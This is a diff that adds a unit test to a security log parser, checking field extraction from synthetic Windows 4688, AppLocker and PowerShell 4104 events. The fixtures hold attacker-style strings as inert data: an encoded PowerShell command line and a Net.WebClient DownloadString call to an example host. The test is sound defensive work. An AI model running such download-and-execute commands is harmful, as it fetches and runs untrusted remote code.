@@ -112,6 +112,47 @@ class ParserTest(unittest.TestCase):
         _, f = parsed("win_kv.log", 2)
         self.assertEqual((f["service"], f["ticket_encryption"]), ("MSSQLSvc01", "0x17"))
 
+    def test_windows_single_quoted_4688_applocker_and_4104(self):
+        """Single-quoted flattened Windows 4688, AppLocker and 4104 events parse completely."""
+        ev4688 = (
+            "EventID=4688 Channel=Security Computer=ws01.corp.example "
+            "SubjectUserName=jdoe SubjectLogonId=0x2f10 NewProcessId=0x44c "
+            "NewProcessName='C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' "
+            "CommandLine='\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" "
+            "-NoProfile -EncodedCommand UwB0AGEAcgB0AC0AUAByAG8AYwBlAHMAcwA=' "
+            "ParentProcessName='C:\\Windows\\System32\\cmd.exe'"
+        )
+        fam, f = families.read({"_raw": ev4688})
+        self.assertEqual(fam.name, "windows")
+        self.assertEqual(f["subject_logon_id"], "0x2f10")
+        self.assertEqual(f["new_process_id"], "0x44c")
+        self.assertIn("-EncodedCommand UwB0AGEAcgB0AC0AUAByAG8AYwBlAHMAcwA=", f["command_line"])
+        self.assertIn(("account", "jdoe", "ran", "process",
+                       r"c:\windows\system32\windowspowershell\v1.0\powershell.exe"), fam.facts(f))
+
+        ev_al = (
+            "EventID=8007 Channel='Microsoft-Windows-AppLocker/MSI and Script' Computer=ws01.corp.example "
+            "PolicyName=SCRIPT RuleName='Block unsigned scripts' TargetProcessId=1100 TargetLogonId=0x2f10 "
+            "FileHash=" + ("a" * 64) + " FullFilePath='C:\\Users\\jdoe\\AppData\\Local\\Temp\\run.ps1'"
+        )
+        fam2, f2 = families.read({"_raw": ev_al})
+        self.assertEqual(fam2.name, "windows")
+        self.assertEqual(f2["policy_name"], "SCRIPT")
+        self.assertEqual(f2["rule_name"], "Block unsigned scripts")
+        self.assertEqual(f2["file_path"], r"C:\Users\jdoe\AppData\Local\Temp\run.ps1")
+        self.assertEqual(f2["file_hash"], "a" * 64)
+        self.assertEqual(f2["target_logon_id"], "0x2f10")
+
+        ev_4104 = (
+            "EventID=4104 Channel=Microsoft-Windows-PowerShell/Operational Computer=ws01.corp.example "
+            "ScriptBlockId=11111111-2222-3333-4444-555555555555 "
+            "ScriptBlockText='(New-Object Net.WebClient).DownloadString('https://cdn.example.com/s.ps1')'"
+        )
+        fam3, f3 = families.read({"_raw": ev_4104})
+        self.assertEqual(fam3.name, "windows")
+        self.assertIn("DownloadString('https://cdn.example.com/s.ps1')", f3["script_block"])
+        self.assertEqual(f3["script_block_id"], "11111111-2222-3333-4444-555555555555")
+
     def test_windows_xml(self):
         fam, f = parsed("win_xml.log")
         self.assertEqual(fam, "windows")
